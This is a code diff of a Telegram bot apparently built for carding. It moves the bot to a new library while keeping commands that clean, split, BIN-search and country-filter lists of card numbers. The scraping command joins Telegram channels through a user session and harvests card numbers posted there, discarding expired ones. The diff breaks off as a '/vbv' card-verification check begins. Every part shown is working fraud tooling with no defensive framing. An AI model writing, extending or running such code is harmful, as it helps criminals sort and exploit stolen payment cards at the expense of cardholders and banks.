+        lines = open(fp, 'r', encoding='utf-8', errors='ignore').readlines()
+        total = len(lines); valid = []; seen = set(); removed = 0
         for line in lines:
-            found = extract_cards_from_text(line)
-            if not found:
-                removed += 1
-                continue
+            found = extract_cards(line)
+            if not found: removed += 1; continue
             for c in found:
-                if is_expired(c):
-                    removed += 1
-                    continue
-                if c in seen:
-                    removed += 1
-                    continue
-                seen.add(c)
-                valid.append(c)
-        out = f"downloads/clean_{message.from_user.id}_{int(time.time())}.txt"
-        with open(out, 'w', encoding='utf-8') as f:
-            for c in valid:
-                f.write(c + "\n")
+                if is_expired(c): removed += 1; continue
+                if c in seen: removed += 1; continue
+                seen.add(c); valid.append(c)
+        out = f"downloads/clean_{msg.from_user.id}_{int(time.time())}.txt"
+        open(out, 'w', encoding='utf-8').write("\n".join(valid) + ("\n" if valid else ""))
         pct = (len(valid) / total * 100) if total else 0
         text = f"""🧹 𝐂𝐥𝐞𝐚𝐧 𝐂𝐨𝐦𝐩𝐥𝐞𝐭𝐞!
 - - - - - - - - - - - - - - - -
@@ -1310,63 +857,43 @@ async def clean_command(message):
 📈 𝐏𝐫𝐢𝐯𝐚𝐭𝐞 %: <code>{esc(f"{pct:.1f}%")}</code>
 - - - - - - - - - - - - - - - -
 🤖 checker v1"""
-        await bot.edit_message_text(premium_emoji(text), message.chat.id, msg.message_id)
+        await context.bot.edit_message_text(premium_emoji(text), msg.chat.id, m.message_id, parse_mode=ParseMode.HTML)
         if valid:
-            with open(out, 'rb') as f:
-                await bot.send_document(message.chat.id, f, caption=premium_emoji(f"✅ Cleaned ({esc(len(valid))})"))
-        try:
-            os.remove(fp)
-            os.remove(out)
-        except Exception:
-            pass
+            await context.bot.send_document(msg.chat.id, open(out, 'rb'), caption=premium_emoji(f"✅ Cleaned ({esc(len(valid))})"), parse_mode=ParseMode.HTML)
+        try: os.remove(fp); os.remove(out)
+        except: pass
     except Exception as e:
-        await bot.edit_message_text(premium_emoji(f"❌ Error: {esc(e)}"), message.chat.id, msg.message_id)
+        await context.bot.edit_message_text(premium_emoji(f"❌ Error: {esc(e)}"), msg.chat.id, m.message_id, parse_mode=ParseMode.HTML)
 
-@bot.message_handler(commands=['split'])
-async def split_command(message):
-    if await banned_guard(message):
-        return
-    if not message.reply_to_message or not message.reply_to_message.document:
-        await bot.reply_to(message, premium_emoji("💡 Reply to a file with /split [number]"))
-        return
-    args = message.text.split()[1:]
+async def split_cmd(update: Update, context: ContextTypes.DEFAULT_TYPE):
+    if await check_ban(update): return
+    msg = update.message
+    if not msg.reply_to_message or not msg.reply_to_message.document:
+        await msg.reply_text(premium_emoji("💡 Reply to a file with /split [number]"), parse_mode=ParseMode.HTML); return
+    args = context.args
     if not args:
-        await bot.reply_to(message, premium_emoji("💡 Usage: <code>/split [parts]</code>"))
-        return
+        await msg.reply_text(premium_emoji("💡 Usage: <code>/split [parts]</code>"), parse_mode=ParseMode.HTML); return
     try:
         np = int(args[0])
-        if np < 2:
-            await bot.reply_to(message, premium_emoji("❌ Minimum parts is 2"))
-            return
-    except Exception:
-        await bot.reply_to(message, premium_emoji("❌ Invalid number"))
-        return
-    msg = await bot.reply_to(message, premium_emoji("📁 Splitting..."))
+        if np < 2: raise ValueError
+    except:
+        await msg.reply_text(premium_emoji("❌ Invalid number"), parse_mode=ParseMode.HTML); return
+    m = await msg.reply_text(premium_emoji("📁 Splitting..."), parse_mode=ParseMode.HTML)
     try:
-        fp = await _download_doc(message.reply_to_message)
-        with open(fp, 'r', encoding='utf-8', errors='ignore') as f:
-            lines = f.readlines()
+        fp = await _download_doc(context.bot, msg.reply_to_message)
+        lines = open(fp, 'r', encoding='utf-8', errors='ignore').readlines()
         cards = []
-        for line in lines:
-            cards.extend(extract_cards_from_text(line))
+        for line in lines: cards.extend(extract_cards(line))
         total = len(cards)
         if total == 0:
-            await bot.edit_message_text(premium_emoji("❌ No valid cards."), message.chat.id, msg.message_id)
-            try:
-                os.remove(fp)
-            except Exception:
-                pass
-            return
+            await context.bot.edit_message_text(premium_emoji("❌ No valid cards."), msg.chat.id, m.message_id, parse_mode=ParseMode.HTML)
+            os.remove(fp); return
         per = total // np
         if per < SPLIT_MIN_PER_PART:
             mx = max(2, total // SPLIT_MIN_PER_PART)
-            await bot.edit_message_text(premium_emoji(f"❌ Cannot split into {esc(np)} parts.\n\n📊 Total: <code>{esc(total)}</code>\n📉 Min/part: <code>{esc(SPLIT_MIN_PER_PART)}</code>\n✅ Max parts: <code>{esc(mx)}</code>"), message.chat.id, msg.message_id)
-            try:
-                os.remove(fp)
-            except Exception:
-                pass
-            return
-        username = message.from_user.username or message.from_user.first_name or "Unknown"
+            await context.bot.edit_message_text(premium_emoji(f"❌ Cannot split into {esc(np)} parts.\n\n📊 Total: <code>{esc(total)}</code>\n📉 Min/part: <code>{esc(SPLIT_MIN_PER_PART)}</code>\n✅ Max parts: <code>{esc(mx)}</code>"), msg.chat.id, m.message_id, parse_mode=ParseMode.HTML)
+            os.remove(fp); return
+        username = msg.from_user.username or msg.from_user.first_name or "Unknown"
         text = f"""📁 𝐏𝐚𝐫𝐭𝐬 𝐂𝐨𝐦𝐩𝐥𝐞𝐭𝐞!
 - - - - - - - - - - - - - - - -
 ⚡ 𝐏𝐚𝐫𝐭𝐬: <code>{esc(np)}</code>
@@ -1376,390 +903,184 @@ async def split_command(message):
 ⚡ 𝐁𝐲: @{esc(username)}
 - - - - - - - - - - - - - - - -
 🤖 checker v1"""
-        await bot.edit_message_text(premium_emoji(text), message.chat.id, msg.message_id)
+        await context.bot.edit_message_text(premium_emoji(text), msg.chat.id, m.message_id, parse_mode=ParseMode.HTML)
         for i in range(np):
-            s = i * per
-            e = s + per if i < np - 1 else total
+            s = i * per; e = s + per if i < np - 1 else total
             part = cards[s:e]
-            pf = f"downloads/part_{i+1}_{message.from_user.id}_{int(time.time())}.txt"
-            with open(pf, 'w', encoding='utf-8') as f:
-                for c in part:
-                    f.write(c + "\n")
-            with open(pf, 'rb') as f:
-                await bot.send_document(message.chat.id, f, caption=premium_emoji(f"📁 Part {esc(i+1)}/{esc(np)} - {esc(len(part))} cards"))
+            pf = f"downloads/part_{i+1}_{msg.from_user.id}_{int(time.time())}.txt"
+            open(pf, 'w', encoding='utf-8').write("\n".join(part) + "\n")
+            await context.bot.send_document(msg.chat.id, open(pf, 'rb'), caption=premium_emoji(f"📁 Part {esc(i+1)}/{esc(np)} - {esc(len(part))} cards"), parse_mode=ParseMode.HTML)
             os.remove(pf)
         os.remove(fp)
     except Exception as e:
-        await bot.edit_message_text(premium_emoji(f"❌ Error: {esc(e)}"), message.chat.id, msg.message_id)
+        await context.bot.edit_message_text(premium_emoji(f"❌ Error: {esc(e)}"), msg.chat.id, m.message_id, parse_mode=ParseMode.HTML)
 
-@bot.message_handler(commands=['bin'])
-async def bin_search(message):
-    if await banned_guard(message):
-        return
-    args = message.text.split()[1:]
+async def bin_cmd(update: Update, context: ContextTypes.DEFAULT_TYPE):
+    if await check_ban(update): return
+    msg = update.message
+    args = context.args
     if not args:
-        await bot.reply_to(message, premium_emoji("💡 Usage: <code>/bin 531260</code>"))
-        return
+        await msg.reply_text(premium_emoji("💡 Usage: <code>/bin 531260</code>"), parse_mode=ParseMode.HTML); return
     prefix = args[0].strip()
     if len(prefix) < 6 or not prefix.isdigit():
-        await bot.reply_to(message, premium_emoji("❌ Prefix must be at least 6 digits"))
-        return
-    msg = await bot.reply_to(message, premium_emoji(f"🔍 Searching <code>{esc(prefix)}</code>..."))
+        await msg.reply_text(premium_emoji("❌ Prefix must be at least 6 digits"), parse_mode=ParseMode.HTML); return
+    m = await msg.reply_text(premium_emoji(f"🔍 Searching <code>{esc(prefix)}</code>..."), parse_mode=ParseMode.HTML)
     try:
         found = []
         for sd in ["downloads", "."]:
-            if not os.path.exists(sd):
-                continue
+            if not os.path.exists(sd): continue
             for fn in os.listdir(sd):
-                if not fn.endswith('.txt'):
-                    continue
+                if not fn.endswith('.txt'): continue
                 try:
-                    with open(os.path.join(sd, fn), 'r', encoding='utf-8', errors='ignore') as f:
-                        for line in f:
-                            for c in extract_cards_from_text(line):
-                                if c.startswith(prefix):
-                                    found.append(c)
-                except Exception:
-                    continue
+                    for line in open(os.path.join(sd, fn), 'r', encoding='utf-8', errors='ignore'):
+                        for c in extract_cards(line):
+                            if c.startswith(prefix): found.append(c)
+                except: continue
         found = list(set(found))
         if not found:
-            await bot.edit_message_text(premium_emoji(f"❌ No cards starting with <code>{esc(prefix)}</code>"), message.chat.id, msg.message_id)
-            return
-        rf = f"downloads/bin_{prefix}_{message.from_user.id}_{int(time.time())}.txt"
-        with open(rf, 'w', encoding='utf-8') as f:
-            for c in found:
-                f.write(c + "\n")
+            await context.bot.edit_message_text(premium_emoji(f"❌ No cards starting with <code>{esc(prefix)}</code>"), msg.chat.id, m.message_id, parse_mode=ParseMode.HTML); return
+        rf = f"downloads/bin_{prefix}_{msg.from_user.id}_{int(time.time())}.txt"
+        open(rf, 'w', encoding='utf-8').write("\n".join(found) + "\n")
         text = f"""🔍 𝐁𝐈𝐍 𝐒𝐞𝐚𝐫𝐜𝐡
 - - - - - - - - - - - - - - - -
 🔢 𝐏𝐫𝐞𝐟𝐢𝐱: <code>{esc(prefix)}</code>
 📊 𝐅𝐨𝐮𝐧𝐝: <code>{esc(len(found))}</code>
 - - - - - - - - - - - - - - - -
 🤖 checker v1"""
-        await bot.edit_message_text(premium_emoji(text), message.chat.id, msg.message_id)
-        with open(rf, 'rb') as f:
-            await bot.send_document(message.chat.id, f, caption=premium_emoji(f"📁 {esc(len(found))} cards"))
+        await context.bot.edit_message_text(premium_emoji(text), msg.chat.id, m.message_id, parse_mode=ParseMode.HTML)
+        await context.bot.send_document(msg.chat.id, open(rf, 'rb'), caption=premium_emoji(f"📁 {esc(len(found))} cards"), parse_mode=ParseMode.HTML)
         os.remove(rf)
     except Exception as e:
-        await bot.edit_message_text(premium_emoji(f"❌ Error: {esc(e)}"), message.chat.id, msg.message_id)
+        await context.bot.edit_message_text(premium_emoji(f"❌ Error: {esc(e)}"), msg.chat.id, m.message_id, parse_mode=ParseMode.HTML)
 
-# ==================== /fl ====================
-FL_STORAGE = {}
-
-def _cards_from_file(fp):
-    if not os.path.exists(fp):
-        return []
-    seen = set()
-    with open(fp, 'r', encoding='utf-8', errors='ignore') as f:
-        for line in f:
-            for c in extract_cards_from_text(line):
-                if c in seen:
-                    continue
-                seen.add(c)
-    return list(seen)
-
-async def _resolve_countries(cards):
-    out = {}
-    bin_cache = {}
-    for c in cards:
-        b = c[:6]
-        if b not in bin_cache:
-            try:
-                bin_cache[b] = await get_country_code(b)
-            except Exception:
-                bin_cache[b] = "Unknown"
-        country = bin_cache[b] or "Unknown"
-        out.setdefault(country, []).append(c)
-    return out
-
-@bot.message_handler(commands=['fl'])
-async def fl_command(message):
-    if await banned_guard(message):
-        return
-    args = message.text.split()[1:]
+async def fl_cmd(update: Update, context: ContextTypes.DEFAULT_TYPE):
+    if await check_ban(update): return
+    msg = update.message; args = context.args
     if args:
         target = args[0].strip().upper()
-        if not message.reply_to_message or not message.reply_to_message.document:
-            await bot.reply_to(message, premium_emoji("💡 Reply to a file with <code>/fl US</code>"))
-            return
-        msg = await bot.reply_to(message, premium_emoji(f"🌐 Filtering for <code>{esc(target)}</code>..."))
+        if not msg.reply_to_message or not msg.reply_to_message.document:
+            await msg.reply_text(premium_emoji("💡 Reply to a file with <code>/fl US</code>"), parse_mode=ParseMode.HTML); return
+        m = await msg.reply_text(premium_emoji(f"🌐 Filtering for <code>{esc(target)}</code>..."), parse_mode=ParseMode.HTML)
         try:
-            fp = await _download_doc(message.reply_to_message)
-            cards = _cards_from_file(fp)
-            out = await _resolve_countries(cards)
+            fp = await _download_doc(context.bot, msg.reply_to_message)
+            cards = []
+            seen = set()
+            for line in open(fp, 'r', encoding='utf-8', errors='ignore'):
+                for c in extract_cards(line):
+                    if c not in seen: seen.add(c); cards.append(c)
+            out = {}
+            bin_cache = {}
+            for c in cards:
+                b = c[:6]
+                if b not in bin_cache: bin_cache[b] = await get_country_code(b)
+                country = bin_cache[b] or "Unknown"
+                out.setdefault(country, []).append(c)
             tc = []
             for cn, cs in out.items():
-                if cn.upper() == target or target in cn.upper():
-                    tc.extend(cs)
+                if cn.upper() == target or target in cn.upper(): tc.extend(cs)
             if not tc:
-                await bot.edit_message_text(premium_emoji(f"❌ No cards for <code>{esc(target)}</code>"), message.chat.id, msg.message_id)
-                try:
-                    os.remove(fp)
-                except Exception:
-                    pass
-                return
-            rf = f"downloads/fl_{target}_{message.from_user.id}_{int(time.time())}.txt"
-            with open(rf, 'w', encoding='utf-8') as f:
-                for c in tc:
-                    f.write(c + "\n")
-            await bot.edit_message_text(premium_emoji(f"✅ Found <code>{esc(len(tc))}</code> cards for <code>{esc(target)}</code>"), message.chat.id, msg.message_id)
-            with open(rf, 'rb') as f:
-                await bot.send_document(message.chat.id, f, caption=premium_emoji(f"🌐 {esc(target)} — {esc(len(tc))} cards"))
-            try:
-                os.remove(fp)
-                os.remove(rf)
-            except Exception:
-                pass
+                await context.bot.edit_message_text(premium_emoji(f"❌ No cards for <code>{esc(target)}</code>"), msg.chat.id, m.message_id, parse_mode=ParseMode.HTML)
+                os.remove(fp); return
+            rf = f"downloads/fl_{target}_{msg.from_user.id}_{int(time.time())}.txt"
+            open(rf, 'w', encoding='utf-8').write("\n".join(tc) + "\n")
+            await context.bot.edit_message_text(premium_emoji(f"✅ Found <code>{esc(len(tc))}</code> cards for <code>{esc(target)}</code>"), msg.chat.id, m.message_id, parse_mode=ParseMode.HTML)
+            await context.bot.send_document(msg.chat.id, open(rf, 'rb'), caption=premium_emoji(f"🌐 {esc(target)} — {esc(len(tc))} cards"), parse_mode=ParseMode.HTML)
+            try: os.remove(fp); os.remove(rf)
+            except: pass
         except Exception as e:
-            await bot.edit_message_text(premium_emoji(f"❌ Error: {esc(e)}"), message.chat.id, msg.message_id)
+            await context.bot.edit_message_text(premium_emoji(f"❌ Error: {esc(e)}"), msg.chat.id, m.message_id, parse_mode=ParseMode.HTML)
         return
-    if not message.reply_to_message or not message.reply_to_message.document:
-        await bot.reply_to(message, premium_emoji("💡 Reply to a file with <code>/fl</code> or <code>/fl US</code>"))
-        return
-    msg = await bot.reply_to(message, premium_emoji("🌐 Analyzing countries..."))
+    if not msg.reply_to_message or not msg.reply_to_message.document:
+        await msg.reply_text(premium_emoji("💡 Reply to a file with <code>/fl</code> or <code>/fl US</code>"), parse_mode=ParseMode.HTML); return
+    m = await msg.reply_text(premium_emoji("🌐 Analyzing countries..."), parse_mode=ParseMode.HTML)
     try:
-        fp = await _download_doc(message.reply_to_message)
-        cards = _cards_from_file(fp)
+        fp = await _download_doc(context.bot, msg.reply_to_message)
+        cards = []
+        seen = set()
+        for line in open(fp, 'r', encoding='utf-8', errors='ignore'):
+            for c in extract_cards(line):
+                if c not in seen: seen.add(c); cards.append(c)
         if not cards:
-            await bot.edit_message_text(premium_emoji("❌ No valid cards."), message.chat.id, msg.message_id)
-            try:
-                os.remove(fp)
-            except Exception:
-                pass
-            return
-        out = await _resolve_countries(cards)
-        sk = f"{message.from_user.id}_{int(time.time())}"
-        FL_STORAGE[sk] = {"fp": fp, "country_map": out, "chat_id": message.chat.id}
+            await context.bot.edit_message_text(premium_emoji("❌ No valid cards."), msg.chat.id, m.message_id, parse_mode=ParseMode.HTML)
+            os.remove(fp); return
+        out = {}
+        bin_cache = {}
+        for c in cards:
+            b = c[:6]
+            if b not in bin_cache: bin_cache[b] = await get_country_code(b)
+            country = bin_cache[b] or "Unknown"
+            out.setdefault(country, []).append(c)
+        sk = f"{msg.from_user.id}_{int(time.time())}"
+        FL_STORAGE[sk] = {"fp": fp, "country_map": out, "chat_id": msg.chat.id}
         sc = sorted(out.items(), key=lambda kv: len(kv[1]), reverse=True)
         lines = ["🌐 <b>Countries found:</b>", ""]
         rows = []
-        for cn, cs in sc:
-            lines.append(f"• <b>{esc(cn)}</b> — <code>{esc(len(cs))}</code>")
-        lines.append("")
-        lines.append("👇 Tap a country to filter:")
+        for cn, cs in sc: lines.append(f"• <b>{esc(cn)}</b> — <code>{esc(len(cs))}</code>")
+        lines.append(""); lines.append("👇 Tap a country to filter:")
         buttons = []
         for cn, cs in sc[:40]:
-            if not cn or cn.lower() == "unknown":
-                continue
+            if not cn or cn.lower() == "unknown": continue
             buttons.append({"text": f"{cn} ({len(cs)})", "callback_data": f"fl_pick_{sk}_{cn}"[:64]})
-        for i in range(0, len(buttons), 2):
-            rows.append(buttons[i:i+2])
-        await bot.edit_message_text(premium_emoji("\n".join(lines)), message.chat.id, msg.message_id, reply_markup=kb(rows))
+        for i in range(0, len(buttons), 2): rows.append(buttons[i:i+2])
+        markup = InlineKeyboardMarkup([[InlineKeyboardButton(**b) for b in row] for row in rows]) if rows else None
+        await context.bot.edit_message_text(premium_emoji("\n".join(lines)), msg.chat.id, m.message_id, reply_markup=markup, parse_mode=ParseMode.HTML)
     except Exception as e:
-        await bot.edit_message_text(premium_emoji(f"❌ Error: {esc(e)}"), message.chat.id, msg.message_id)
+        await context.bot.edit_message_text(premium_emoji(f"❌ Error: {esc(e)}"), msg.chat.id, m.message_id, parse_mode=ParseMode.HTML)
 
-@bot.callback_query_handler(func=lambda call: call.data.startswith("fl_pick_"))
-async def fl_pick_callback(call):
+async def fl_pick_callback(update: Update, context: ContextTypes.DEFAULT_TYPE):
+    q = update.callback_query; await q.answer()
     try:
-        await bot.answer_callback_query(call.id)
-    except Exception:
-        pass
-    try:
-        parts = call.data.split("_", 3)
-        sk = parts[2]
-        cn = parts[3] if len(parts) > 3 else ""
+        parts = q.data.split("_", 3)
+        sk = parts[2]; cn = parts[3] if len(parts) > 3 else ""
         entry = FL_STORAGE.get(sk)
         if not entry:
-            try:
-                await bot.answer_callback_query(call.id, "Expired. Run /fl again.", show_alert=True)
-            except Exception:
-                pass
-            return
+            await q.answer("Expired. Run /fl again.", show_alert=True); return
         ccards = None
         for c, cs in entry["country_map"].items():
-            if c.upper() == cn.upper():
-                ccards = cs
-                break
+            if c.upper() == cn.upper(): ccards = cs; break
         if not ccards:
-            try:
-                await bot.answer_callback_query(call.id, "No cards for this country.", show_alert=True)
-            except Exception:
-                pass
-            return
+            await q.answer("No cards for this country.", show_alert=True); return
         rf = f"downloads/fl_{cn}_{int(time.time())}.txt"
-        with open(rf, 'w', encoding='utf-8') as f:
-            for c in ccards:
-                f.write(c + "\n")
-        with open(rf, 'rb') as f:
-            await bot.send_document(entry["chat_id"], f, caption=premium_emoji(f"🌐 <b>{esc(cn)}</b> — <code>{esc(len(ccards))}</code> cards"))
-        try:
-            os.remove(rf)
-        except Exception:
-            pass
+        open(rf, 'w', encoding='utf-8').write("\n".join(ccards) + "\n")
+        await context.bot.send_document(entry["chat_id"], open(rf, 'rb'), caption=premium_emoji(f"🌐 <b>{esc(cn)}</b> — <code>{esc(len(ccards))}</code> cards"), parse_mode=ParseMode.HTML)
+        os.remove(rf)
     except Exception as e:
-        try:
-            await bot.answer_callback_query(call.id, f"Error: {str(e)[:80]}", show_alert=True)
-        except Exception:
-            pass
+        try: await q.answer(f"Error: {str(e)[:80]}", show_alert=True)
+        except: pass
 
-# ==================== /scr ====================
-async def _resolve_channel(link):
-    link = link.strip()
-    if "t.me/+" in link or "joinchat" in link:
-        m = re.search(r'(?:t\.me/\+|joinchat/)([A-Za-z0-9_-]+)', link)
-        if not m:
-            return None, "Invalid invite link", None, False, False
-        ih = m.group(1)
-        try:
-            info = await tg_client(CheckChatInviteRequest(ih))
-            if isinstance(info, tl_types.ChatInviteAlready):
-                return info.chat, None, ih, False, False
-            if isinstance(info, tl_types.ChatInvitePeek):
-                return info.chat, None, ih, False, False
-            if isinstance(info, tl_types.ChatInvite):
-                return None, None, ih, True, False
-        except FloodWaitError as e:
-            return None, f"FloodWait: {e.seconds}s", ih, False, False
-        except Exception as e:
-            return None, f"Invite check failed: {e}", ih, False, False
-        return None, None, ih, True, False
-    m = re.match(r'https?://t\.me/([A-Za-z0-9_]{4,})', link) or re.match(r'@?([A-Za-z0-9_]{4,})', link)
-    if not m:
-        return None, "Invalid link", None, False, False
-    un = m.group(1)
-    try:
-        e = await tg_client.get_entity(un)
-        return e, None, None, False, False
-    except ChannelPrivateError:
-        return None, "private", None, False, False
-    except UsernameNotOccupiedError:
-        return None, "not_found", None, False, False
-    except UsernameInvalidError:
-        return None, "invalid_username", None, False, False
-    except Exception as e:
-        s = str(e).lower()
-        if "stars" in s or "premium" in s:
-            return None, "stars_required", None, False, True
-        return None, f"resolve_error: {e}", None, False, False
-
-async def _join_channel(link, ih):
-    if ih:
-        try:
-            await tg_client(ImportChatInviteRequest(ih))
-            return True, None, False
-        except InviteRequestSentError:
-            return False, "join_request_sent", False
-        except FloodWaitError as e:
-            return False, f"floodwait_{e.seconds}", False
-        except Exception as e:
-            s = str(e).lower()
-            if "stars" in s or "payment" in s:
-                return False, "stars_required", True
-            return False, f"join_failed: {e}", False
-    try:
-        e = await tg_client.get_entity(link)
-        await tg_client(JoinChannelRequest(e))
-        return True, None, False
-    except InviteRequestSentError:
-        return False, "join_request_sent", False
-    except Exception as e:
-        s = str(e).lower()
-        if "stars" in s or "payment" in s:
-            return False, "stars_required", True
-        return False, f"join_failed: {e}", False
-
-async def scrape_channel(link, amount, user_id):
-    if not tg_client:
-        return {"error": "Telethon not configured. Use /set_session first."}
-    limit = get_scr_limit(user_id)
-    if amount > limit:
-        return {"error": f"Limit exceeded. Your max is {limit} per call."}
-    t_start = time.time()
-    entity, err, ih, needs_join, is_stars = await _resolve_channel(link)
-    if err == "private":
-        return {"error": "Channel is private and you're not a member."}
-    if err == "not_found":
-        return {"error": "Channel/Group not found."}
-    if err == "invalid_username":
-        return {"error": "Invalid username."}
-    if err == "stars_required" or is_stars:
-        return {"error": "stars_required", "stars": True, "link": link}
-    if err and not needs_join:
-        return {"error": err}
-    if needs_join:
-        joined, jerr, sflag = await _join_channel(link, ih)
-        if sflag:
-            return {"error": "stars_required", "stars": True, "link": link}
-        if jerr == "join_request_sent":
-            return {"error": "join_request_sent"}
-        if jerr and jerr.startswith("floodwait"):
-            return {"error": jerr}
-        if not joined and jerr:
-            return {"error": jerr}
-        entity, err, _, _, _ = await _resolve_channel(link)
-        if not entity:
-            return {"error": f"Joined but cannot resolve: {err}"}
-    if not entity:
-        return {"error": "Cannot resolve entity."}
-    cards = set()
-    removed = 0
-    scanned = 0
-    async for msg in tg_client.iter_messages(entity, limit=None):
-        scanned += 1
-        if not msg or not msg.message:
-            continue
-        for c in extract_cards_from_text(msg.message):
-            if len(cards) >= amount:
-                break
-            if is_expired(c):
-                removed += 1
-                continue
-            cards.add(c)
-        if len(cards) >= amount:
-            break
-        if scanned > amount * 50 + 5000:
-            break
-    return {"cards": list(cards), "found": len(cards), "removed": removed,
-            "scanned": scanned, "time": round(time.time() - t_start, 2), "amount": amount}
-
-@bot.message_handler(commands=['scr'])
-async def scr_command(message):
-    if await banned_guard(message):
-        return
-    args = message.text.split()[1:]
+async def scr_cmd(update: Update, context: ContextTypes.DEFAULT_TYPE):
+    if await check_ban(update): return
+    msg = update.message; args = context.args
     if len(args) < 2:
-        await bot.reply_to(message, premium_emoji("💡 Usage: <code>/scr [link] [amount]</code>"))
-        return
+        await msg.reply_text(premium_emoji("💡 Usage: <code>/scr [link] [amount]</code>"), parse_mode=ParseMode.HTML); return
     link = args[0].strip()
     try:
         amount = int(args[1])
-        if amount <= 0:
-            raise ValueError
-    except Exception:
-        await bot.reply_to(message, premium_emoji("❌ Invalid amount."))
-        return
-    user_id = message.from_user.id
+        if amount <= 0: raise ValueError
+    except:
+        await msg.reply_text(premium_emoji("❌ Invalid amount."), parse_mode=ParseMode.HTML); return
+    user_id = msg.from_user.id
     limit = get_scr_limit(user_id)
     if amount > limit:
-        await bot.reply_to(message, premium_emoji(f"❌ Max {esc(limit)} for your tier."))
-        return
+        await msg.reply_text(premium_emoji(f"❌ Max {esc(limit)} for your tier."), parse_mode=ParseMode.HTML); return
     if not tg_client:
-        await bot.reply_to(message, premium_emoji("❌ Telethon not configured. Ask admin to use /set_session."))
-        return
-    msg = await bot.reply_to(message, premium_emoji(f"📥 Scraping <code>{esc(link)}</code> for {esc(amount)} cards..."))
+        await msg.reply_text(premium_emoji("❌ Telethon not configured. Ask admin to use /set_session."), parse_mode=ParseMode.HTML); return
+    m = await msg.reply_text(premium_emoji(f"📥 Scraping <code>{esc(link)}</code> for {esc(amount)} cards..."), parse_mode=ParseMode.HTML)
     try:
         res = await scrape_channel(link, amount, user_id)
         if res.get("error") == "stars_required":
-            await bot.edit_message_text(premium_emoji(f"⭐ <b>Channel requires Telegram Stars.</b>\n\n🔗 {esc(link)}\n\nPay for the channel, then re-run /scr."), message.chat.id, msg.message_id)
-            return
+            await context.bot.edit_message_text(premium_emoji(f"⭐ <b>Channel requires Telegram Stars.</b>\n\n🔗 {esc(link)}\n\nPay for the channel, then re-run /scr."), msg.chat.id, m.message_id, parse_mode=ParseMode.HTML); return
         if res.get("error") == "join_request_sent":
-            await bot.edit_message_text(premium_emoji(f"⏳ <b>Join request sent.</b>\n\nWait for admin approval on <code>{esc(link)}</code>."), message.chat.id, msg.message_id)
-            return
+            await context.bot.edit_message_text(premium_emoji(f"⏳ <b>Join request sent.</b>\n\nWait for admin approval on <code>{esc(link)}</code>."), msg.chat.id, m.message_id, parse_mode=ParseMode.HTML); return
         if res.get("error"):
-            await bot.edit_message_text(premium_emoji(f"❌ {esc(res['error'])}"), message.chat.id, msg.message_id)
-            return
-        cards = res["cards"]
-        found = res["found"]
-        removed = res["removed"]
-        taken = res["time"]
-        amt = res["amount"]
-        un = message.from_user.username or message.from_user.first_name or "Unknown"
+            await context.bot.edit_message_text(premium_emoji(f"❌ {esc(res['error'])}"), msg.chat.id, m.message_id, parse_mode=ParseMode.HTML); return
+        cards = res["cards"]; found = res["found"]; removed = res["removed"]
+        taken = res["time"]; amt = res["amount"]
+        un = msg.from_user.username or msg.from_user.first_name or "Unknown"
         if found == 0:
-            await bot.edit_message_text(premium_emoji("❌ No cards extracted."), message.chat.id, msg.message_id)
-            return
+            await context.bot.edit_message_text(premium_emoji("❌ No cards extracted."), msg.chat.id, m.message_id, parse_mode=ParseMode.HTML); return
         rf = f"downloads/scr_{user_id}_{int(time.time())}.txt"
-        with open(rf, 'w', encoding='utf-8') as f:
-            for c in cards:
-                f.write(c + "\n")
+        open(rf, 'w', encoding='utf-8').write("\n".join(cards) + "\n")
         cond = f"\n• 𝐂𝐨𝐧𝐝𝐢𝐭𝐢𝐨𝐧: channel only had <code>{esc(found)}</code>" if found < amt else ""
         text = f"""📥 𝐒𝐜𝐫𝐚𝐩𝐞 𝐑𝐞𝐬𝐮𝐥𝐭
 - - - - - - - - - - - - - - - -
@@ -1771,547 +1092,508 @@ async def scr_command(message):
 👤 𝐑𝐞𝐪 𝐁𝐲: @{esc(un)}
 - - - - - - - - - - - - - - - -
 🤖 checker v1"""
-        await bot.edit_message_text(premium_emoji(text), message.chat.id, msg.message_id)
-        with open(rf, 'rb') as f:
-            await bot.send_document(message.chat.id, f, caption=premium_emoji(f"📥 {esc(found)} cards extracted"))
-        try:
-            os.remove(rf)
-        except Exception:
-            pass
+        await context.bot.edit_message_text(premium_emoji(text), msg.chat.id, m.message_id, parse_mode=ParseMode.HTML)
+        await context.bot.send_document(msg.chat.id, open(rf, 'rb'), caption=premium_emoji(f"📥 {esc(found)} cards extracted"), parse_mode=ParseMode.HTML)
+        os.remove(rf)
     except Exception as e:
-        await bot.edit_message_text(premium_emoji(f"❌ Error: {esc(e)}"), message.chat.id, msg.message_id)
+        await context.bot.edit_message_text(premium_emoji(f"❌ Error: {esc(e)}"), msg.chat.id, m.message_id, parse_mode=ParseMode.HTML)
 
-# ==================== Helper: resolve user id/username ====================
-async def resolve_target_user(message, arg):
-    arg = arg.strip()
-    if arg.isdigit():
-        return int(arg), None
-    if tg_client:
+# ==================== TELETHON SCRAPE HELPERS ====================
+async def _resolve_channel(link):
+    link = link.strip()
+    if "t.me/+" in link or "joinchat" in link:
+        m = re.search(r'(?:t\.me/\+|joinchat/)([A-Za-z0-9_-]+)', link)
+        if not m: return None, "Invalid invite link", None, False, False
+        ih = m.group(1)
         try:
-            uname = arg.lstrip("@")
-            ent = await tg_client.get_entity(uname)
-            return ent.id, None
-        except Exception as e:
-            return None, str(e)
-    return None, "Telethon not configured; use numeric ID only."
+            info = await tg_client(CheckChatInviteRequest(ih))
+            if isinstance(info, tl_types.ChatInviteAlready): return info.chat, None, ih, False, False
+            if isinstance(info, tl_types.ChatInvitePeek): return info.chat, None, ih, False, False
+            if isinstance(info, tl_types.ChatInvite): return None, None, ih, True, False
+        except FloodWaitError as e: return None, f"FloodWait: {e.seconds}s", ih, False, False
+        except Exception as e: return None, f"Invite check failed: {e}", ih, False, False
+        return None, None, ih, True, False
+    m = re.match(r'https?://t\.me/([A-Za-z0-9_]{4,})', link) or re.match(r'@?([A-Za-z0-9_]{4,})', link)
+    if not m: return None, "Invalid link", None, False, False
+    un = m.group(1)
+    try:
+        e = await tg_client.get_entity(un)
+        return e, None, None, False, False
+    except ChannelPrivateError: return None, "private", None, False, False
+    except UsernameNotOccupiedError: return None, "not_found", None, False, False
+    except UsernameInvalidError: return None, "invalid_username", None, False, False
+    except Exception as e:
+        s = str(e).lower()
+        if "stars" in s or "premium" in s: return None, "stars_required", None, False, True
+        return None, f"resolve_error: {e}", None, False, False
 
-# ==================== /vbv & /sq ====================
-@bot.message_handler(commands=['vbv'])
-async def vbv_check(message):
-    if await banned_guard(message):
-        return
-    uid = message.from_user.id
-    ALL_USERS.add(uid)
